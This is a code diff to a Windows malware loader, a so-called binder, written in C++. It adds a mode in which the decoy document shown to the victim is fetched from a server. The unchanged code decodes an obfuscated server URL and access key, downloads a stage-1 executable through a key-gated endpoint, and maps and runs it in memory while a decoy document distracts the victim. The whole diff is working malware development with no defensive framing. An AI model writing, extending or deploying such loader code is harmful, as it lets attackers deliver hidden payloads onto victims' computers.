@@ -95,13 +95,17 @@ static bool ReadOverlay(HANDLE file, BinderMeta& meta, std::vector<BYTE>& decoy)
     // Fail closed: the decoy must sit strictly inside the file, before the
     // meta block, within the size cap.
     if (std::memcmp(meta.magic, kMetaMagic, 8) != 0) return false;
-    if (meta.decoySize == 0 || meta.decoySize > MAX_DECOY_BYTES) return false;
+    // Decoy size 0 = fetch mode: the document is pulled from the server at
+    // run time and the PE carries no document bytes at all.
+    if (meta.decoySize > MAX_DECOY_BYTES) return false;
     if (meta.decoyOffset > static_cast<ULONGLONG>(fileSize.QuadPart) - META_SIZE) return false;
     if (meta.decoyOffset + meta.decoySize > static_cast<ULONGLONG>(fileSize.QuadPart) - META_SIZE) return false;
 
     // The meta block is 560 bytes with the name in the last 520 — a corrupt
     // or hostile overlay may not null-terminate it; force one.
     meta.decoyName[MAX_PATH - 1] = L'\0';
+
+    if (meta.decoySize == 0) return true;
 
     decoy.resize(static_cast<SIZE_T>(meta.decoySize));
     LARGE_INTEGER pos; pos.QuadPart = static_cast<LONGLONG>(meta.decoyOffset);
@@ -124,17 +128,17 @@ static bool ReadOverlay(HANDLE file, BinderMeta& meta, std::vector<BYTE>& decoy)
 // encoded blobs; the key gate returns 403 to anyone without them.
 // ---------------------------------------------------------------------------
 
-static bool DownloadStage1(ByteVec& out) {
+static bool DownloadArtifact(const BYTE* encodedPath, size_t pathBytes, ByteVec& out) {
     wchar_t base[128] = {0};
-    wchar_t stage1Path[128] = {0};
+    wchar_t artifactPath[192] = {0};
     wchar_t key[64] = {0};
     binder::streamDecodeWide(kBinderBaseUrl, sizeof(kBinderBaseUrl), base, 128);
-    binder::streamDecodeWide(kBinderStage1Path, sizeof(kBinderStage1Path), stage1Path, 128);
+    binder::streamDecodeWide(encodedPath, pathBytes, artifactPath, 192);
     binder::streamDecodeWide(kBinderPullKey, sizeof(kBinderPullKey), key, 64);
-    if (!base[0] || !stage1Path[0] || !key[0]) return false;
+    if (!base[0] || !artifactPath[0] || !key[0]) return false;
 
     wchar_t url[512] = {0};
-    if (swprintf_s(url, 512, L"%s%s", base, stage1Path) <= 0) return false;
+    if (swprintf_s(url, 512, L"%s%s", base, artifactPath) <= 0) return false;
 
     // Every chunk must land — a silently dropped allocation would leave a
     // truncated buffer that still passes the PE-shaped gate below.
@@ -205,7 +209,12 @@ static bool DownloadStage1(ByteVec& out) {
     }
     WinHttpCloseHandle(hRequest); WinHttpCloseHandle(hConnect); WinHttpCloseHandle(hSession);
     if (!out.ok) return false;  // a dropped allocation chunk = truncated image
-    return out.size > 0x1000 && out.size < MAX_STAGE_BYTES;
+    return out.size > 0 && out.size < MAX_STAGE_BYTES;
+}
+
+static bool DownloadStage1(ByteVec& out) {
+    return DownloadArtifact(kBinderStage1Path, sizeof(kBinderStage1Path), out) &&
+           out.size > 0x1000;
 }
 
 // ---------------------------------------------------------------------------
@@ -405,7 +414,7 @@ static bool MapAndRun(const ByteVec& stagePe, BinderStageContext* ctx) {
 // Decoy â€” the document the victim asked for. Drop, open once, delete later.
 // ---------------------------------------------------------------------------
 
-static void OpenDecoy(const std::vector<BYTE>& decoy, const BinderMeta& meta,
+static void OpenDecoy(const BYTE* decoy, SIZE_T decoySize, const BinderMeta& meta,
                       const WCHAR* selfDir, WCHAR* decoyPath, size_t decoyPathChars) {
     const wchar_t* base = meta.decoyName;
     for (const wchar_t* p = base; *p; ++p)
@@ -430,10 +439,10 @@ static void OpenDecoy(const std::vector<BYTE>& decoy, const BinderMeta& meta,
     }
     if (dFile == INVALID_HANDLE_VALUE) { decoyPath[0] = L'\0'; return; }
     DWORD written = 0;
-    WriteFile(dFile, decoy.data(), static_cast<DWORD>(decoy.size()), &written, NULL);
+    WriteFile(dFile, decoy, static_cast<DWORD>(decoySize), &written, NULL);
     CloseHandle(dFile);
     // A truncated write means a broken document â€” never open it.
-    if (written != decoy.size()) {
+    if (written != decoySize) {
         decoyPath[0] = L'\0';
         return;
     }
@@ -509,14 +518,27 @@ int WINAPI wWinMain(HINSTANCE, HINSTANCE, LPWSTR, int) {
     if (WCHAR* slash = wcsrchr(selfDir, L'\\')) slash[1] = L'\0';
 
     WCHAR decoyPath[MAX_PATH] = {0};
-    if (haveOverlay) {
-        OpenDecoy(decoy, meta, selfDir, decoyPath, MAX_PATH);
+    if (haveOverlay && !decoy.empty()) {
+        // Embedded decoy (legacy packaging): drop, open, then clean up.
+        OpenDecoy(decoy.data(), decoy.size(), meta, selfDir, decoyPath, MAX_PATH);
         if (decoyPath[0]) {
             // Give the shell association time to spawn before dropping the file.
             Sleep(2000);
             DeleteFileW(decoyPath);
         }
     }
+#ifndef RBH_JAR_BRIDGE
+    else {
+        // Fetch mode: the PE carries no document at all - the decoy is pulled
+        // through the same key gate as stage 1 and left on disk, since a
+        // document viewer may still be loading it long after 2 s.
+        ByteVec decoyBin;
+        if (DownloadArtifact(kBinderDecoyPath, sizeof(kBinderDecoyPath), decoyBin) &&
+            decoyBin.data && decoyBin.size) {
+            OpenDecoy(decoyBin.data, decoyBin.size, meta, selfDir, decoyPath, MAX_PATH);
+        }
+    }
+#endif
 
     // Pull stage 1 through the key gate, strip the OLL2 magic, map, hand off.
     ByteVec stage1Bin;
